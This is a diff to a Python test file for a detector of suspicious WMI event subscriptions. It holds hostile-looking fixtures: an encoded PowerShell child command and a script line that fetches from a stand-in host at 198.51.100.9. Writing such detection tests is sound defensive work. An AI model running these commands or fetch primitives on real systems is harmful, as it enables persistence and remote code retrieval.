@@ -62,7 +62,10 @@ def test_r14_wmiprvse_suspicious_child() -> None:
             "CommandLine": "powershell.exe -NoProfile -EncodedCommand AAAA",
         }
     ]
-    assert "R14" in _rules(_sub(), processes=processes)
+    assessment = assess_subscription(_sub(), processes=processes)
+    assert "R14" in {item.rule_id for item in assessment.evidence}
+    assert assessment.critical is True
+    assert assessment.blocked is True
 
 
 def test_r14_ignores_benign_child() -> None:
@@ -73,7 +76,9 @@ def test_r14_ignores_benign_child() -> None:
             "CommandLine": r"C:\Windows\System32\notepad.exe",
         }
     ]
-    assert "R14" not in _rules(_sub(), processes=processes)
+    assessment = assess_subscription(_sub(), processes=processes)
+    assert "R14" not in {item.rule_id for item in assessment.evidence}
+    assert assessment.critical is False
 
 
 def test_r03_network_primitive() -> None:
@@ -83,7 +88,10 @@ def test_r03_network_primitive() -> None:
             "ScriptText": 'new ActiveXObject("MSXML2.XMLHTTP").open("GET", "http://198.51.100.9/x")'
         },
     )
-    assert "R03" in _rules(sub)
+    assessment = assess_subscription(sub)
+    assert "R03" in {item.rule_id for item in assessment.evidence}
+    assert assessment.critical is True
+    assert assessment.blocked is True
 
 
 def test_r11_custom_namespaces() -> None:
